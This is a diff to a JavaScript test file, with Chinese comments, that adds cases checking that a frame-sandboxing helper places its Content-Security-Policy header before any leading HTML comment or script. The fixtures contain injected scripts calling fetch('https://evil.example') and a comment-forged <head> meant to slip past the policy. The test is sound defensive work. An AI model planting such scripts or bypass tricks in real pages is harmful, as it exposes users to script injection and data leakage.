@@ -85,6 +85,11 @@ test('取作品：SVG 取标签之间，网页优先取代码块；放进隔离�
   const framed = probeFrameDocument('<html><head><title>x</title></head><body><script>fetch("https://example.com")</script></body></html>');
   assert.match(framed, /<head><meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data:">/);
   assert.match(probeFrameDocument('<canvas></canvas><script>1</script>'), /^<!doctype html><html><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy"/);
+  // 前置注释伪造 <head> 或前置 <script> 绕不过 CSP：CSP 必须落在所有脚本与注释之前。
+  const commented = probeFrameDocument('<!-- <head> --><script>fetch("https://evil.example")</script><html><head></head></html>');
+  assert.ok(commented.indexOf('Content-Security-Policy') > 0 && commented.indexOf('Content-Security-Policy') < commented.indexOf('<!-- <head> -->'), '前置注释和脚本不得排在 CSP 之前');
+  const scriptFirst = probeFrameDocument('<script>fetch("https://evil.example")</script><head></head>');
+  assert.ok(scriptFirst.indexOf('Content-Security-Policy') > 0 && scriptFirst.indexOf('Content-Security-Policy') < scriptFirst.indexOf('<script>'), '前置脚本不得排在 CSP 之前');
   assert.match(probeSvgUrl('<svg>#</svg>'), /^data:image\/svg\+xml;charset=utf-8,%3Csvg%3E%23%3C%2Fsvg%3E$/);
 });
 
